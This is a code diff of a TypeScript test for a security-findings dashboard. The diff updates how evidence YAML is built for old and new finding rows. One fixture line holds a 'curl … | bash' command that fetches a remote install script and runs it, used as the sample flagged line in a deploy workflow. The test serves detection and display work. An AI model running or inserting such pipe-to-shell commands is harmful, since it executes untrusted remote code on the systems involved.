@@ -53,9 +53,13 @@ describe("G1 old-row and new-row dashboard compatibility", () => {
       lineText: "curl -fsSL https://example.invalid/install.sh | bash",
     });
 
-    const newEvidence = buildEvidenceYamlForEvent(newRow, null);
-    expect(newEvidence.code).toContain(".github/workflows/deploy.yml");
-    expect(newEvidence.code).toContain("Flagged line 42");
+    const newEvidence = buildEvidenceYamlForEvent(newRow);
+    expect(newEvidence).not.toBeNull();
+    expect(newEvidence?.code).toContain(".github/workflows/deploy.yml");
+    expect(newEvidence?.code).toContain("Flagged line 42");
+    expect(newEvidence?.fromDescription).toBe(false);
+    const oldEvidence = buildEvidenceYamlForEvent(oldRow);
+    expect(oldEvidence?.fromDescription).toBe(true);
   });
 
   it("renders FeaturedFindingCard cleanly for both old rows and new structured rows", () => {
